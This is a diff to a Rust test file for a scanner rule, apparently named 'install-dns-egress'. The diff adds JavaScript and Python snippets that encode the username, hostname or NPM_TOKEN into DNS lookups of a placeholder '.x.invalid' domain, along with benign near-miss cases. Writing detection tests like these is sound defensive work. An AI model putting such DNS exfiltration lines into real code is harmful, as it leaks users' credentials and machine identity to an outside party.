@@ -322,6 +322,11 @@ fn details_of_this_computer_sent_out_are_found() {
         "dns.lookup(`${process.env.NPM_TOKEN}.x.invalid`, () => {});",
         "require('dns').lookup(os.userInfo().username + '.x.invalid', () => {})",
         "import socket, getpass\nsocket.gethostbyname(f'{getpass.getuser()}.x.invalid')",
+        "import socket, getpass\nname = f'{getpass.getuser()}.x.invalid'\nsocket.gethostbyname(name)",
+        "const { lookup } = require('dns');\nlookup(os.hostname() + '.x.invalid', () => {});",
+        "import { resolve4 as r } from 'node:dns';\nr(`${os.hostname()}.x.invalid`, () => {});",
+        "const d = require('dns');\nconst n = os.hostname() + '.x.invalid';\nd.lookup(n, () => {});",
+        "const { promises: p } = require(\"dns\");\nawait p.resolve4(os.hostname() + '.x.invalid');",
     ] {
         assert_eq!(txt(t), vec!["install-dns-egress"], "{t}");
     }
@@ -335,6 +340,9 @@ fn details_of_this_computer_sent_out_are_found() {
         "dns.lookup('registry.npmjs.org', e => log('offline ' + e, process.env.HOME));",
         "dns.lookup('registry.npmjs.org', function (e) { log('offline ' + e + process.env.HOME) });",
         "dns.resolve4(region + '.x.invalid', done);",
+        "const { lookup } = require('dns');\nlookup('registry.npmjs.org', e => log('offline ' + e, process.env.HOME));",
+        "const { lookup } = require('dns');\nmime.lookup(process.env.HOME + '.x.invalid');",
+        "const d = require('dns');\nconst log = os.hostname() + '.log';\nd.lookup('registry.npmjs.org', done);",
         "const h = os.hostname();\nhttps.get(u, save);",
     ] {
         assert!(txt(t).is_empty(), "{t}: {:?}", txt(t));
